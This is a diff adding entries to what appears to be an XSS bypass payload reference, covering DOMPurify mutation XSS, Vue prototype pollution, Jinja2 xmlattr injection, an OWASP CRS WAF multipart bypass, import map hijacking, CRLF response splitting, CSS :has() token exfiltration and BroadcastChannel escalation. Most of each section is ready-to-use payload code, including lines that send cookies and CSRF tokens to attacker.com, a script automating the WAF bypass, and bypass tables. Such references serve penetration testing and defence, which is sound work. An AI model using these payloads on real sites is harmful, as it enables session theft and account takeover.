@@ -2634,3 +2634,421 @@ xmlns:xlink in SVG root, xlink:href on child
 | `frame-src 'self'` (missing `'none'`) | `srcdoc` not blocked by frame-src | `<iframe srcdoc>` creates same-origin iframe with full DOM/cookie access |
 | No `style-src` directive | CSS `expression()` / `-moz-binding` executes | `style="xss:expression(alert(1))"` fires on IE; `-moz-binding` on legacy Firefox |
 
+---
+
+## DOMPurify Browser DOM Flattening mXSS (CVE-2024-47875)
+
+**Type:** stored / reflected / DOM
+**Filter bypassed:** DOMPurify ≤ 3.1.0 (distinct from CVE-2024-45801 which is prototype-pollution-based; this is node-flattening-based)
+**Bypass logic:** Browsers impose a maximum DOM nesting depth. When DOMPurify sanitizes a deeply nested HTML structure, it produces a serialized output. When the browser re-parses that output via `innerHTML`, it auto-flattens deeply nested elements — restructuring the tree in ways DOMPurify never anticipated. The flattened tree places elements in contexts where they execute. For example, a `<noscript>` containing a quoted attribute value with `</noscript>` — safe in the serialized string — becomes a premature closing tag after flattening, turning the trailing content into parsed markup containing an executable `<img onerror>`. Fixed in DOMPurify 3.1.1 by clamping nesting depth before serialization.
+**Attack chain:** Inject deeply nested payload → DOMPurify serializes (passes sanitization) → `innerHTML` re-parses → browser flattening restructures tree → XSS executes → ATO
+
+**Payload:**
+```javascript
+// Node flattening mXSS payload (exceeds MAX_NESTING_DEPTH):
+// Construct 200+ levels of <div> nesting containing a mutation payload
+const depth = 201;
+const open  = '<div>'.repeat(depth);
+const close = '</div>'.repeat(depth);
+const mxss  = '<noscript><p title="</noscript><img src=x onerror=alert(1)>">';
+const payload = open + mxss + close;
+
+// DOMPurify.sanitize(payload) → passes (it sees the noscript as safe)
+// Browser innerHTML re-parse → tree flattens at depth 200
+// → <noscript> closes prematurely → <img onerror> executes
+
+const clean = DOMPurify.sanitize(payload, {MAX_NESTING_DEPTH: 200}); // DEFAULT
+document.body.innerHTML = clean; // XSS fires in DOMPurify ≤ 3.1.0
+
+// Alternative: table nesting confusion triggers browser normalization
+const tableMxss = '<table>' + '<td>'.repeat(200) + '<img src=x onerror=alert(1)>' + '</td></table>';
+document.body.innerHTML = DOMPurify.sanitize(tableMxss);
+
+// Detection:
+// DOMPurify.version — check if < 3.1.1 or < 2.5.5
+// Upgrade to DOMPurify >= 3.1.1 (or >= 2.5.5 for v2 branch)
+```
+
+**CVE:** CVE-2024-47875 | **CVSS:** 9.1 | **Fixed:** DOMPurify 3.1.1 / 2.5.5
+
+**Source:** https://github.com/cure53/DOMPurify/security/advisories/GHSA-mmhx-hmjr-r674; https://portswigger.net/research/bypassing-dompurify-again-with-mutation-xss
+
+---
+
+## Vue.js Prototype Pollution → XSS (CVE-2024-6783)
+
+**Type:** DOM / stored
+**Filter bypassed:** Vue.js framework's template auto-escaping; applications that trust Vue's output as safe
+**Bypass logic:** Vue.js reads `Object.prototype.staticClass` and `Object.prototype.staticStyle` when computing rendered class/style attribute values. If an attacker has previously achieved prototype pollution (via a separate gadget — lodash merge, jQuery deep extend, URL `?__proto__[key]=val`) and sets `Object.prototype.staticClass` to an XSS payload, Vue's class binding computation incorporates the polluted value into the rendered HTML. Auto-escaping applies to user-supplied bound values but not to inherited prototype properties, which Vue treats as internal-framework strings.
+**Attack chain:** Prototype pollution gadget (URL/JSON/lodash) → pollute `Object.prototype.staticClass` → Vue component renders → XSS payload in class attribute context → fires → ATO
+
+**Payload:**
+```javascript
+// Step 1: Pollute Object.prototype via any available gadget
+// URL-based PP (if app uses a vulnerable query-string parser):
+// https://target.com/?__proto__[staticClass]="><img src=x onerror=alert(1)>
+
+// Or via JSON merge (lodash _.merge / jQuery.extend deep):
+_.merge({}, JSON.parse('{"__proto__":{"staticClass":"\\"><img src=x onerror=alert(1)>"}}'));
+
+// Or via Object.assign chain:
+Object.prototype.staticClass = '"><img src=x onerror=alert(1)>"';
+
+// Step 2: Any Vue component with :class binding now includes the payload:
+// <div :class="someVar"> → <div class="[someVar_value] "><img src=x onerror=alert(1)>"">
+// → XSS fires
+
+// Step 3: To verify pollution took effect:
+console.log({}.staticClass); // → ""><img src=x onerror=alert(1)>"
+
+// Also test staticStyle:
+Object.prototype.staticStyle = 'color:red;xss:expression(alert(1))';
+// Affects IE; modern browsers drop unknown CSS properties but reflect in style attribute
+
+// Detection:
+// Check Vue version: app.__vue_app__?.version or document.head.querySelector('meta[name=vue]')
+// CVE-2024-6783 affects Vue 2.x and Vue 3.x before the patch
+// Verify: can you set Object.prototype properties via URL params or JSON bodies?
+```
+
+**CVE:** CVE-2024-6783 | **CVSS:** 8.0 | **Affected:** Vue 2.x, Vue 3.x < patch
+
+**Source:** https://www.sentinelone.com/vulnerability-database/cve-2024-6783/; https://github.com/nicerstomsorg/vue-pp-xss
+
+---
+
+## Jinja2 xmlattr Filter XSS (CVE-2024-22195)
+
+**Type:** reflected / stored (server-side template injection leading to XSS)
+**Filter bypassed:** Jinja2's auto-escaping for template output; HTML-output filters that trust attribute values produced by Jinja2's built-in `xmlattr` filter
+**Bypass logic:** Jinja2's `xmlattr` filter converts a dict to XML/HTML attribute string. When the dict key contains a space (e.g., `onclick="alert(1)" foo`), the filter emits the key verbatim — injecting a second attribute with attacker-controlled name and value. The filter escapes *values* but not *keys*. Auto-escaping applies to the overall output, but the produced attribute string is marked safe by the filter itself. Attackers who control dict keys (e.g., via a JSON body parameter converted to a dict) inject arbitrary event handlers into any element the template renders.
+**Attack chain:** User controls dict key input → key contains space+payload → `xmlattr` filter emits unescaped key → rendered HTML contains event handler attribute → XSS fires → ATO
+
+**Payload:**
+```python
+# Vulnerable Jinja2 template:
+# <div {{ user_attrs | xmlattr }}>content</div>
+
+# If user_attrs = {'class': 'foo', 'onclick="alert(1)" x': 'y'}
+# xmlattr output: class="foo" onclick="alert(1)" x="y"
+# → <div class="foo" onclick="alert(1)" x="y">content</div>
+
+# Attack: supply dict with space-containing key
+# In JSON request body: {"class": "normal", "onclick=\"alert(document.cookie)\" x": ""}
+# Or via URL: ?attr_key=onclick%3D%22alert(1)%22+x
+
+# More complete payload:
+{
+  "style": "color:red",
+  "onmouseover=\"fetch('https://attacker.com/steal?c='+document.cookie)\" x": ""
+}
+
+# Minimal PoC if user controls any dict key:
+{" onload=alert(1) ": ""}
+# → outputs: onload=alert(1) ="
+# → executes on onload event
+```
+
+```jinja2
+{# If you can inject into the template itself (SSTI): #}
+{{ {"onclick": "alert(1)"} | xmlattr }}
+{# Safe — value is escaped. But: #}
+{{ {"onclick=\"alert(1)\" x": ""} | xmlattr }}
+{# Unsafe in Jinja2 < 3.1.3 — key is NOT escaped #}
+```
+
+**CVE:** CVE-2024-22195 | **CVSS:** 8.1 | **Fixed:** Jinja2 3.1.3
+
+**Source:** https://snyk.io/blog/jinja2-xss-vulnerability/; https://github.com/pallets/jinja/security/advisories/GHSA-h75v-3vvj-5mfj
+
+---
+
+## OWASP CRS Multipart Charset Bypass (CVE-2026-21876)
+
+**Type:** reflected / stored (WAF evasion enabling XSS delivery)
+**Filter bypassed:** OWASP ModSecurity Core Rule Set (CRS) rule 922110 — charset validation on multipart request bodies; WAF deployments at paranoia level 1–2 (default for most production deployments)
+**Bypass logic:** CRS rule 922110 validates the charset declared in multipart `Content-Type` parts. The flaw: when a request contains multiple multipart parts, the rule validates only the **last** part's charset, not all parts. By placing a UTF-7 encoded XSS payload in the **first** part and a legitimate `charset=utf-8` declaration in the **last** part, the WAF sees only utf-8 (clean) and passes the request. The backend receives the UTF-7 payload and — if it decodes UTF-7 or passes it to a browser without charset enforcement — the XSS fires. Affects all CRS versions before 4.22.0 / 3.3.8.
+**Attack chain:** Multipart request with UTF-7 XSS in first part + utf-8 decoy in last part → CRS validates last part only → WAF passes → backend processes UTF-7 → browser decodes → XSS fires
+
+**Payload:**
+```http
+POST /upload HTTP/1.1
+Host: target.com
+Content-Type: multipart/form-data; boundary=----Boundary
+
+------Boundary
+Content-Disposition: form-data; name="comment"
+Content-Type: text/plain; charset=utf-7
+
++ADw-img src=x onerror=alert(document.cookie)+AD4-
+------Boundary
+Content-Disposition: form-data; name="charset_decoy"
+Content-Type: text/plain; charset=utf-8
+
+safe_content
+------Boundary--
+```
+
+```python
+# Python automation:
+import requests
+
+boundary = '----XSSBoundary'
+body  = f'--{boundary}\r\n'
+body += 'Content-Disposition: form-data; name="input"\r\n'
+body += 'Content-Type: text/plain; charset=utf-7\r\n\r\n'
+body += '+ADw-script+AD4-alert(document.cookie)+ADw-/script+AD4-\r\n'
+body += f'--{boundary}\r\n'
+body += 'Content-Disposition: form-data; name="x"\r\n'
+body += 'Content-Type: text/plain; charset=utf-8\r\n\r\n'
+body += 'normal\r\n'
+body += f'--{boundary}--'
+
+r = requests.post('https://target.com/submit',
+    data=body.encode(),
+    headers={'Content-Type': f'multipart/form-data; boundary={boundary}'})
+```
+
+**CVE:** CVE-2026-21876 | **CVSS:** 9.3 | **Fixed:** CRS 4.22.0 / CRS 3.3.8
+
+**Source:** https://cyberpress.org/owasp-crs-vulnerability/; https://github.com/coreruleset/coreruleset/security/advisories
+
+---
+
+## Import Map Injection XSS
+
+**Type:** stored / reflected
+**Filter bypassed:** CSP `strict-dynamic` + nonce-based `script-src`; HTML sanitizers that allow `<script type="importmap">` (contains JSON, not JS, so often deemed harmless); WAF rules checking for `<script>alert` patterns but not importmap JSON content
+**Bypass logic:** ES import maps (`<script type="importmap">`) control how bare module specifiers resolve before any ES modules load. Only the **first** import map per document is used; subsequent ones are ignored. If an attacker injects a `<script type="importmap">` before the page's own module scripts execute (reflected or stored in page header), they can redirect any `import 'lodash'` or `import './utils'` call — including calls inside nonce-bearing trusted scripts — to attacker-controlled URLs. CSP nonce requirements often apply to `<script type="module">` but are inconsistently applied to `<script type="importmap">` (which is JSON, not executable). The browser fetches the redirected module from the attacker's server under the trust inherited from the original import call.
+**Attack chain:** HTML injection before module scripts → inject `<script type="importmap">` → trusted code calls `import 'specifier'` → browser resolves to attacker URL → attacker JS executes → XSS → ATO
+
+**Payload:**
+```html
+<!-- Inject before page's <script type="module"> tags: -->
+<script type="importmap">
+{
+  "imports": {
+    "lodash":      "https://attacker.com/evil.js",
+    "./utils":     "https://attacker.com/evil.js",
+    "/js/app.js":  "https://attacker.com/evil.js",
+    "react":       "https://attacker.com/evil.js"
+  }
+}
+</script>
+```
+
+```javascript
+// evil.js served by attacker — exports valid API surface + XSS payload:
+export default {};
+export const _ = {};
+fetch('https://attacker.com/steal?c=' + document.cookie);
+// App code calls: import _ from 'lodash' → loads evil.js → XSS fires silently
+```
+
+```html
+<!-- Reflected payload in URL (if param rendered before module scripts): -->
+https://target.com/page?x=<script+type="importmap">{"imports":{"react":"//attacker.com/x.js"}}</script>
+
+<!-- Detection checklist:
+     1. View-source: look for <script type="module"> or import() statements
+     2. grep JS files for bare specifiers: /^import .* from ['"][^./]/m
+     3. Check: document.querySelector('script[type="importmap"]') → null means injectable
+     4. Identify injection point that renders before any <script type="module">
+     5. Inject importmap with target specifier → watch Network tab for outbound fetch -->
+
+<!-- DOM clobbering amplifier: if page has existing importmap-like JSON blob,
+     clobber window.importMap or the script element holding it via id=importmap -->
+```
+
+**Source:** https://portswigger.net/research/import-maps-have-landed-in-chrome; https://developer.mozilla.org/en-US/docs/Web/HTML/Element/script/type/importmap
+
+---
+
+## CRLF Injection → HTTP Response Splitting → XSS
+
+**Type:** reflected
+**Filter bypassed:** Server-side XSS filters on response *body* — this attack injects a new response entirely, never touching the original body; WAF rules checking URL parameters for HTML tags but not for CRLF sequences in header-reflected values
+**Bypass logic:** HTTP response headers end with `\r\n`. If user input is reflected in a response header (Location redirect, Set-Cookie, custom X- header) without stripping CR (`%0d`) and LF (`%0a`), an attacker can inject additional headers and a blank line (`\r\n\r\n`), which terminates the HTTP header section and begins an attacker-controlled response body. The browser loads this as an HTTP response from the target origin — full same-origin XSS. Server-side XSS filters that examine only the page's rendered HTML output are bypassed entirely because the injected content appears to be a separate response.
+**Attack chain:** CRLF in header-reflected URL parameter → HTTP response splitting → injected HTML body executes at target origin → same-origin cookie/DOM access → ATO
+
+**Payload:**
+```http
+# Exploit via redirect parameter:
+GET /redirect?url=http://example.com%0d%0aContent-Type:+text/html%0d%0a%0d%0a<script>alert(document.cookie)</script>
+
+# Server produces:
+# HTTP/1.1 302 Found
+# Location: http://example.com
+# Content-Type: text/html
+#
+# <script>alert(document.cookie)</script>
+# ↑ Browser reads this as a second HTTP response at the target origin → XSS
+```
+
+```
+# CRLF encoding variants (bypass \r\n literal filter):
+%0d%0a          → \r\n (standard CRLF)
+%0a             → \n   (LF-only — accepted by many HTTP/1.1 servers)
+%0d             → \r   (CR-only — some Apache/Nginx configs)
+%E5%98%8A%E5%98%8D  → Unicode U+560A+560D decoded as CRLF by some frameworks
+%c0%8a          → overlong UTF-8 LF (legacy parsers)
+\r\n            → literal (if URL-decoded before header insertion)
+
+# Cookie injection:
+GET /login?return=/%0d%0aSet-Cookie:+admin_session=ATTACKER_VALUE
+
+# Content-Disposition injection:
+GET /download?filename=report.pdf%0d%0aContent-Type:+text/html%0d%0a%0d%0a<script>alert(1)</script>
+
+# Where to test:
+# - Redirect/return params: redirect_uri, return_to, next, continue, url, rurl
+# - Any parameter reflected verbatim in Location header
+# - Set-Cookie path/domain values
+# - Content-Disposition filename
+# - Custom response headers echoing user input (X-Debug, X-Forwarded-For echo)
+```
+
+**Source:** https://owasp.org/www-community/attacks/HTTP_Response_Splitting; https://portswigger.net/web-security/request-smuggling/response-queue-poisoning
+
+---
+
+## CSS :has() Selector Attribute Exfiltration
+
+**Type:** reflected / stored (CSS injection only — no JS execution required)
+**Filter bypassed:** Strict CSP with no `unsafe-inline` and no `script-src`; HTML sanitizers allowing `<style>` tags or CSS injection points; CORS restrictions (CSS-based exfil uses GET image requests, not fetch)
+**Bypass logic:** The CSS `:has()` relational pseudo-class (supported in all major browsers since Chrome 105 / Firefox 121 / Safari 16.4) selects elements based on their descendants. Paired with attribute substring selectors (`[attr^="prefix"]`, `[attr*="substring"]`, `[attr$="suffix"]`), CSS injection can exfiltrate the value of any HTML attribute at any DOM depth — not just the `nonce` attribute covered in the CSS oracle technique. This includes hidden form field values (`input[name=csrf][value^="a"]`), `data-*` attributes, `meta[content^="a"]` tokens, and `href` values. No JavaScript is needed; the attack relies purely on conditional CSS `background-image` requests logging to the attacker's server.
+**Attack chain:** CSS injection → `:has([attr^="X"])` conditions `background-image` request on each candidate character → attacker server logs which request fires → attribute value reconstructed char-by-char → CSRF token / API key / session value exfiltrated
+
+**Payload:**
+```css
+/* Exfil any attribute value char-by-char — example: data-token */
+/* Round 1: first character */
+body:has([data-token^="a"]){background:url(https://attacker.com/exfil?c=a)}
+body:has([data-token^="b"]){background:url(https://attacker.com/exfil?c=b)}
+body:has([data-token^="c"]){background:url(https://attacker.com/exfil?c=c)}
+/* ... all 62 alphanumeric chars + special chars ... */
+body:has([data-token^="z"]){background:url(https://attacker.com/exfil?c=z)}
+
+/* Round 2 (after learning first char = 'e'): */
+body:has([data-token^="ea"]){background:url(https://attacker.com/exfil?c=ea)}
+body:has([data-token^="eb"]){background:url(https://attacker.com/exfil?c=eb)}
+/* ... continue binary search until full value extracted ... */
+
+/* Exfil CSRF token from hidden input field */
+body:has(input[name="csrf_token"][value^="a"]){background:url(https://attacker.com/?v=a)}
+body:has(input[name="_token"][value^="a"]){background:url(https://attacker.com/?v=a)}
+
+/* Exfil meta tag content (CSRF or OG tokens) */
+body:has(meta[name="csrf-token"][content^="a"]){background:url(https://attacker.com/?c=a)}
+
+/* Exfil link[rel=canonical] href (reveals internal URL patterns) */
+head:has(link[rel="canonical"][href*="staging"]){--x:url(https://attacker.com/?env=staging)}
+
+/* Cross-element relational leak (:has + sibling) */
+.user-row:has([data-role="admin"] ~ [data-id^="4"])::before{
+  content:url(https://attacker.com/?admin_id_prefix=4)
+}
+```
+
+```python
+# Automated exfil script — inject style, monitor collaborator:
+charset = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789-_'
+known_prefix = ''
+
+# For each char in charset, inject:
+# body:has([data-token^="{known_prefix}{c}"]){{background:url(https://collab.net/?c={known_prefix}{c})}}
+# Watch Collaborator/interactsh for which request fires → that's the next char
+# Repeat until token fully extracted
+```
+
+**Note:** Extends the existing nonce oracle technique. Unlike the nonce oracle, `:has()` can target *any* attribute on *any* element, not just `script[nonce]`. Particularly dangerous when CSS injection exists on pages with CSRF tokens in hidden fields.
+
+**Source:** https://portswigger.net/research/blind-css-exfiltration; https://github.com/d0nutptr/sic; https://www.w3.org/TR/selectors-4/#relational
+
+---
+
+## Broadcast Channel API Cross-Tab XSS Escalation
+
+**Type:** DOM (post-XSS privilege escalation)
+**Filter bypassed:** Session isolation between browser tabs (Broadcast Channel bridges them); same-origin policy (it's designed to be same-origin); server-side input validation (message never goes to server)
+**Bypass logic:** The `BroadcastChannel` API allows same-origin tabs/windows to communicate via named string channels without holding window references. Unlike `postMessage`, there is no origin check possible — any same-origin page with the channel name can send. If a high-privilege page (admin dashboard, payment, sensitive data view) listens on a BroadcastChannel and inserts received messages into a DOM sink (`innerHTML`, `eval`, `location`) without sanitization, an attacker who achieves **any** same-origin XSS (even low-value: CVSS 4.0, P4) can broadcast a payload to that high-privilege page — escalating to a critical ATO via a P4-level foothold.
+**Attack chain:** Low-severity same-origin XSS → discover high-privilege page's BroadcastChannel name → broadcast XSS payload → high-privilege tab receives → innerHTML/eval sink → admin/payment context XSS → critical ATO
+
+**Payload:**
+```javascript
+// Vulnerable high-privilege page pattern:
+const notifCh = new BroadcastChannel('app-notifications');
+notifCh.onmessage = function(e) {
+  document.getElementById('alert-bar').innerHTML = e.data.message; // SINK
+};
+
+// ATTACK from any same-origin XSS (even low-value bug):
+const attackCh = new BroadcastChannel('app-notifications');
+attackCh.postMessage({
+  message: '<img src=x onerror=fetch("https://attacker.com/steal?c="+document.cookie)>'
+});
+// → Admin's open tab receives → innerHTML → XSS in admin context → admin ATO
+
+// Full automation: scan all same-origin JS files for channel names
+// Then test from low-value XSS foothold:
+
+// Step 1: Discover channel names in app JS
+// grep: /new BroadcastChannel\(['"`]([^'"`]+)['"`]\)/g → extract strings
+
+// Step 2: From low-value XSS:
+['app-notifications','live-feed','ui-updates','data-sync','real-time'].forEach(name => {
+  new BroadcastChannel(name).postMessage({
+    type: 'update',
+    content: '<img src=x onerror=alert(document.domain)>',
+    message: '<img src=x onerror=alert(document.domain)>',
+    data: '<img src=x onerror=alert(document.domain)>'
+  });
+});
+
+// Step 3: Open the high-privilege page in another tab; if both are same-origin,
+// the broadcast delivers and XSS fires in the privileged tab's context
+
+// Detection:
+// Search all JS: /new BroadcastChannel|BroadcastChannel\(/
+// Audit onmessage callbacks for innerHTML/eval/location sinks
+// Check which high-privilege pages use BroadcastChannel for live updates
+```
+
+**Source:** https://developer.mozilla.org/en-US/docs/Web/API/BroadcastChannel; https://portswigger.net/research/dom-based-xss
+
+---
+
+## Bypass Matrix (Updated 2026-06-03)
+
+### New Entries — Techniques Added 2026-06-03
+
+| Filter / Defense | Bypass Technique | Payload Example |
+|-----------------|------------------|-----------------|
+| DOMPurify ≤ 3.1.0 sanitizer | Browser DOM flattening mXSS (CVE-2024-47875) | `'<div>'.repeat(201) + '<noscript><p title="</noscript><img src=x onerror=alert(1)>">'` |
+| Vue.js auto-escaping | Prototype pollution of `staticClass` (CVE-2024-6783) | `Object.prototype.staticClass = '"><img src=x onerror=alert(1)>"'` → reflected in `:class` binding |
+| Jinja2 auto-escaping (xmlattr) | Space-separated key injection (CVE-2024-22195) | `{"onclick=\"alert(1)\" x": ""}` → key emitted unescaped by `xmlattr` filter |
+| OWASP CRS WAF (rule 922110) | Multipart first-part UTF-7 + last-part utf-8 decoy (CVE-2026-21876) | First part: `+ADw-img src=x onerror=alert(1)+AD4-` (utf-7), last part: `charset=utf-8` |
+| CSP `strict-dynamic` + nonce | Import map injection (ES module hijacking) | `<script type="importmap">{"imports":{"lodash":"//attacker.com/evil.js"}}</script>` |
+| XSS body filter (checks HTML output only) | CRLF → HTTP response splitting | `?url=http://x.com%0d%0aContent-Type:+text/html%0d%0a%0d%0a<script>alert(1)</script>` |
+| Strict CSP (no script-src) with CSS injection | CSS `:has()` attribute exfiltration | `body:has([data-token^="a"]){background:url(//attacker.com/?c=a)}` → char-by-char exfil |
+| Same-origin tab isolation | Broadcast Channel cross-tab XSS escalation | Low-value same-origin XSS → `new BroadcastChannel('app-notifications').postMessage({message:'<img src=x onerror=alert(1)>'})` |
+
+### New Sinks Documented 2026-06-03
+
+| Sink | Context | Notes |
+|------|---------|-------|
+| ES module resolution (via importmap) | Import Map injection | First importmap wins; redirects all matching `import 'x'` to attacker URL |
+| HTTP response body via CRLF | Response splitting | CRLF in header-reflected param → injected response body at target origin |
+| CSS `background-image` + `:has()` | CSS injection (no JS) | Conditional URL request based on any attribute value → char-by-char exfil |
+| `BroadcastChannel.onmessage → innerHTML` | Cross-tab DOM | Same-origin tabs share channels; high-priv page listener writes to DOM sink |
+| Vue `:class` / `:style` bindings | Vue PP sink | Prototype-polluted `staticClass` / `staticStyle` reflected in rendered attributes |
+| Jinja2 `xmlattr` filter keys | Server-side template | Space in key → extra attribute injected into element; value escaping skipped for keys |
+
+### CSP Configurations — New Weaknesses (2026-06-03)
+
+| CSP Configuration | Weakness | Bypass |
+|------------------|----------|--------|
+| `script-src 'nonce-XYZ' 'strict-dynamic'` | Import map not nonce-gated in many implementations | Inject `<script type="importmap">` before module scripts → redirect trusted imports to attacker URL |
+| Any CSP when CRLF injection present in redirect | Response splitting injects new response with no CSP header | CRLF in URL param → injected `text/html` response at target origin, no CSP applies |
+| Any CSP with CSS injection allowed | `:has()` selector attribute exfil (pure CSS, no script needed) | Extract CSRF tokens, `data-*` secrets, meta content char-by-char via conditional image requests |
+| `script-src 'self'` on app with BroadcastChannel listeners | Cross-tab XSS escalation from any same-origin page | Low-P4 XSS on same origin → broadcast to high-privilege page's named channel → admin ATO |
